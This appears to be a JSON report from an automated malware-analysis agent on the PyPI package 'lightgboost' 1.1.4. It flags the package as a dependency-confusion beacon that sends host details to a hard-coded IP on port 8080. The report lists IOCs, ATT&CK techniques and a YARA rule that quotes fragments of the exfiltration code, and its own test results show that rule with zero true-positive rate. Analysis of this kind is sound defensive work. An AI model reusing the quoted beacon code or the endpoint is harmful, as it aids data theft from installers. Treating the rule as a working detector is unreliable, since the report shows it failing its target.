@@ -1,0 +1,165 @@
+{
+  "package": {
+    "name": "lightgboost",
+    "version": "1.1.4",
+    "sha256": "2f89c36e451282dad162e1c6a3cd9d0eb3eabdf5c68d530022eb754c97bb08f4",
+    "files_count": 6
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "",
+    "behavior_type": "dependency_confusion_beacon",
+    "confidence": "medium",
+    "sources": []
+  },
+  "behaviors": [
+    {
+      "description": "Trong __init__.py: thu thập thông tin máy (hostname, hệ điều hành, IP, thư mục) rồi gửi ra ngoài tới máy chủ bên ngoài (35.170.187.220)",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "pxz/__init__.py",
+        "line": 28,
+        "snippet": "encoded_params = urlencode(system_info, safe=':/') # Ensures special characters are not encoded"
+      },
+      "evidence_ids": [
+        "E8",
+        "E9"
+      ],
+      "added_by": "agent"
+    },
+    {
+      "description": "Gói gửi thông tin máy chủ đến một địa chỉ IP cố định.",
+      "evidence": {
+        "tool": "semgrep_scan",
+        "file": "pxz/__init__.py",
+        "line": 36,
+        "snippet": "req = Request(full_url)"
+      },
+      "evidence_ids": [
+        "E5",
+        "E6"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "http://35.170.187.220:8080/",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "pxz/__init__.py",
+        "line": 31
+      }
+    },
+    {
+      "type": "ip",
+      "value": "35.170.187.220",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "pxz/__init__.py",
+        "line": 31
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: gói PyPI lightgboost==1.1.4 phát tán mã độc qua kho gói",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1082",
+      "name": "System Information Discovery",
+      "evidence": "semgrep_scan: rule cmp198-host-info-exfil tại pxz/__init__.py:36",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1041",
+      "name": "Exfiltration Over C2 Channel",
+      "evidence": "semgrep_scan: rule cmp198-host-info-exfil tại pxz/__init__.py:36",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_dependency_confusion_beacon\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-31\"\n        hash = \"2f89c36e451282dad162e1c6a3cd9d0eb3eabdf5c68d530022eb754c97bb08f4\"\n        package = \"lightgboost==1.1.4\"\n        behavior = \"dependency_confusion_beacon\"\n    strings:\n        $ioc0 = \"35.170.187.220\" ascii wide nocase\n        $ioc0_b64 = \"35.170.187.220\" base64\n        $near0 = \"req = Request(full_url)\" ascii\n        $near1 = \"response = urlopen(req, timeout=10)\" ascii\n        $near2 = \"full_url = f\\\"{server_url}?{encoded_params}\\\"\" ascii\n        $near3 = \"if response.getcode() == 200:\" ascii\n        $near4 = \"print(\\\"[*] System info sent successfully.\\\")\" ascii\n        $near5 = \"server_url = \\\"http://35.170.187.220:8080/\\\"\" ascii\n        $near6 = \"print(f\\\"[!] Server error: {response.getcode()}\\\")\" ascii\n        $near7 = \"except URLError as e:\" ascii\n        $near8 = \"encoded_params = urlencode(system_info, safe=':/')  # Ensures sp\" ascii\n        $near9 = \"print(f\\\"[!] Connection failed: {e.reason}\\\")\" ascii\n        $near10 = \"\\\"currentTime\\\": current_time\" ascii\n        $near11 = \"\\\"currentDirectory\\\": current_dir,\" ascii\n    condition:\n        filesize < 2MB and (any of ($ioc*) or 9 of ($near*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 2,
+    "tool_calls": 4,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 7002,
+    "seconds": 13.93,
+    "ram_peak_mb": 460.9,
+    "ram_agent_peak_mb": 128.4,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 3,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": true,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 1,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule Semgrep ERROR cmp198-host-info-exfil (dependency_confusion_beacon)",
+    "verify_targets": 1,
+    "verify": "scanner",
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "rule_manh"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 12,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 2,
+      "levels": [
+        1,
+        2
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 4,
+      "family_filter": "dependency_confusion_beacon",
+      "meets_target": false,
+      "ioc_only": {
+        "tpr": 0.0,
+        "fpr": 0.0,
+        "tpr_other": 0.0
+      },
+      "ms": 680
+    },
+    "package_subdir": "tmp/tmp8k7onmxx/lightgboost"
+  },
+  "log_file": "eval/results/20261231_chinhthuc-200x3/logs/20261231_010008_322321_2025-02-05-lightgboost-v1.1.4.jsonl"
+}
